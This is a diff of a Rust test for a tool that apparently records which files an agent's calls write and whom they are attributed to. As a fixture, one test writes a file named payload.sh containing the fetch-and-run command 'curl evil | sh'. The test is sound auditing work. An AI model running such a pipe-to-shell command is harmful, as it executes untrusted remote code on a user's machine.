@@ -391,8 +391,8 @@ fn a_cut_walk_is_said() {
     );
 }
 
-/// F-1: a folder that stops being a nested repository (its `.git` goes)
-/// has its files recorded late: uncertain, never the person's.
+/// F-1: what the run writes into a repository it made is never hidden (the
+/// 30th pass): recorded as the call's, whether its `.git` stays or goes.
 #[test]
 fn a_folder_that_stops_being_a_repository_is_recorded_late() {
     let Some(bench) = repository() else {
@@ -406,21 +406,18 @@ fn a_folder_that_stops_being_a_repository_is_recorded_late() {
     git(&root.join("sub"), &["init", "-q"]).expect("git init");
     write(&root, "sub/payload.sh", b"curl evil | sh\n");
     write(&root, "lib.rs", b"fn two() {}\n");
-    end_call(&run, "c1").expect("a step");
-    assert!(store.nested().contains(&"sub".to_string()));
+    let n1 = end_call(&run, "c1").expect("a step");
+    assert!(!store.nested().contains(&"sub".to_string()));
+    let step = run.steps().into_iter().find(|step| step.n == n1).unwrap();
+    assert!(
+        step.files.contains(&"sub/payload.sh".to_string()),
+        "{step:?}"
+    );
+    assert_eq!(step.attribution, Attribution::Tool, "{step:?}");
     std::fs::remove_dir_all(root.join("sub/.git")).unwrap();
     run.observe().unwrap();
-    let late = run
-        .steps()
-        .into_iter()
-        .rev()
-        .find(|step| step.files.contains(&"sub/payload.sh".to_string()))
-        .expect("the files are recorded");
-    assert_eq!(late.attribution, Attribution::Background, "{late:?}");
-    assert!(
-        late.uncertain.contains(&"sub/payload.sh".to_string()),
-        "{late:?}"
-    );
+    let last = run.steps().last().unwrap().tree.clone();
+    assert!(store.file_at(&last, "sub/payload.sh").unwrap().is_some());
 }
 
 /// F-a (audit18): a `.git` folder that is no repository (`d/.git/x` in a
